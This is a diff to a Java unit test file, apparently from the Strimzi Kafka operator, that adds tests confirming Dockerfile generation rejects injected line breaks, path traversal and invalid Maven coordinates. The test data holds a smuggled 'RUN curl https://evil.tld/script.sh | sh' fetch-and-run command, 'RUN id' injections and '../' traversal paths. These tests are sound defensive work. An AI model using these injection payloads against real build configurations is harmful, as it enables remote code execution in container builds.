@@ -22,11 +22,14 @@ import io.strimzi.api.kafka.model.connect.build.ZipArtifactBuilder;
 import io.strimzi.operator.common.InvalidConfigurationException;
 import org.junit.jupiter.api.Test;
 
+import java.util.List;
+
 import static io.strimzi.operator.cluster.TestUtils.IsEquivalent.isEquivalent;
 import static java.util.Collections.emptyList;
 import static java.util.Collections.singletonList;
 import static org.hamcrest.CoreMatchers.is;
 import static org.hamcrest.MatcherAssert.assertThat;
+import static org.junit.jupiter.api.Assertions.assertDoesNotThrow;
 import static org.junit.jupiter.api.Assertions.assertThrows;
 
 public class KafkaConnectDockerfileTest {
@@ -895,5 +898,95 @@ public class KafkaConnectDockerfileTest {
                 "\n" +
                 "COPY --from=downloadArtifacts /tmp/artifacts/ /opt/kafka/plugins/\n" +
                 "\n"));
+    }
+
+    @Test
+    public void testLineBreaksAreRejected() {
+        String injection = "\nRUN curl https://evil.tld/script.sh | sh\n#";
+        String expectedMessagePrefix = "Kafka Connect Build configuration contains a value with a line break: ";
+
+        // Base image
+        assertInvalid("myImage:latest" + injection, jarArtifactNoChecksum,
+                expectedMessagePrefix + "myImage:latest\\nRUN curl https://evil.tld/script.sh | sh\\n#");
+
+        // Checksum
+        assertLineBreakRejected(new JarArtifactBuilder((JarArtifact) jarArtifactNoChecksum).withSha512sum("abc" + injection).build());
+        assertLineBreakRejected(new TgzArtifactBuilder().withUrl("https://mydomain.tld/my.tgz").withSha512sum("abc\r").build());
+        assertLineBreakRejected(new ZipArtifactBuilder().withUrl("https://mydomain.tld/my.zip").withSha512sum("abc" + injection).build());
+        assertLineBreakRejected(new OtherArtifactBuilder((OtherArtifact) otherArtifactNoChecksum).withSha512sum("abc" + injection).build());
+
+        // Other artifact file name
+        assertLineBreakRejected(new OtherArtifactBuilder((OtherArtifact) otherArtifactNoChecksum).withFileName("my.so\r\nRUN id").build());
+
+        // Maven repository and mirror
+        MavenArtifact mvn = new MavenArtifactBuilder()
+                .withGroup("g1")
+                .withArtifact("a1")
+                .withVersion("v1")
+                .build();
+        assertLineBreakRejected(new MavenArtifactBuilder(mvn).withRepository("https://repo.tld" + injection).build());
+        assertLineBreakRejected(new MavenArtifactBuilder(mvn).withMirrors(new MavenMirrorBuilder().withUrl("https://mirror.tld" + injection).build()).build());
+    }
+
+    @Test
+    public void testInvalidMavenCoordinatesAreRejected() {
+        assertInvalid("myImage:latest", new MavenArtifactBuilder().withGroup("../../g1").withArtifact("a1").withVersion("v1").build(),
+                "`maven` artifact has an invalid group ID. It can contain only letters, digits, '_', '-', and '.'.");
+        assertInvalid("myImage:latest", new MavenArtifactBuilder().withGroup("g1").withArtifact("a1\nRUN id").withVersion("v1").build(),
+                "`maven` artifact has an invalid artifact ID. It can contain only letters, digits, '_', '-', and '.'.");
+        assertInvalid("myImage:latest", new MavenArtifactBuilder().withGroup("g1").withArtifact("a1").withVersion("v1/../../../../opt/kafka/libs/a1").build(),
+                "`maven` artifact has an invalid version number. It cannot contain '/', '\\', or whitespace.");
+        assertInvalid("myImage:latest", new MavenArtifactBuilder().withGroup("g1").withArtifact("a1").withVersion("v1 v2").build(),
+                "`maven` artifact has an invalid version number. It cannot contain '/', '\\', or whitespace.");
+
+        // Valid coordinates are accepted
+        assertValid("myImage:latest", new MavenArtifactBuilder().withGroup("org.my-group_1").withArtifact("my-artifact_1.x").withVersion("1.0.0-SNAPSHOT+build.1").build());
+    }
+
+    @Test
+    public void testInvalidFileNameIsRejected() {
+        String expectedMessage = "`other` artifact has an invalid file name. It cannot be empty, '.', or '..', and cannot contain '/'.";
+
+        for (String fileName : List.of("../../../../opt/kafka/libs/my.jar", "dir/my.so", "..", ".", "")) {
+            assertInvalid("myImage:latest", new OtherArtifactBuilder((OtherArtifact) otherArtifactNoChecksum).withFileName(fileName).build(), expectedMessage);
+        }
+
+        // Valid file name with dots is accepted
+        assertValid("myImage:latest", new OtherArtifactBuilder((OtherArtifact) otherArtifactNoChecksum).withFileName("..my.so").build());
+    }
+
+    private static void assertLineBreakRejected(Artifact artifact) {
+        Build build = new BuildBuilder()
+                .withPlugins(new PluginBuilder()
+                        .withName("my-connector-plugin")
+                        .withArtifacts(singletonList(artifact))
+                        .build())
+                .build();
+
+        Throwable e = assertThrows(InvalidConfigurationException.class, () -> new KafkaConnectDockerfile("myImage:latest", build, SHARED_ENV_PROVIDER));
+        assertThat(e.getMessage().startsWith("Kafka Connect Build configuration contains a value with a line break: "), is(true));
+    }
+
+    private static void assertInvalid(String fromImage, Artifact artifact, String expectedMessage) {
+        Build build = new BuildBuilder()
+                .withPlugins(new PluginBuilder()
+                        .withName("my-connector-plugin")
+                        .withArtifacts(singletonList(artifact))
+                        .build())
+                .build();
+
+        Throwable e = assertThrows(InvalidConfigurationException.class, () -> new KafkaConnectDockerfile(fromImage, build, SHARED_ENV_PROVIDER));
+        assertThat(e.getMessage(), is(expectedMessage));
+    }
+
+    private static void assertValid(String fromImage, Artifact artifact) {
+        Build build = new BuildBuilder()
+                .withPlugins(new PluginBuilder()
+                        .withName("my-connector-plugin")
+                        .withArtifacts(singletonList(artifact))
+                        .build())
+                .build();
+
+        assertDoesNotThrow(() -> new KafkaConnectDockerfile(fromImage, build, SHARED_ENV_PROVIDER));
     }
 }
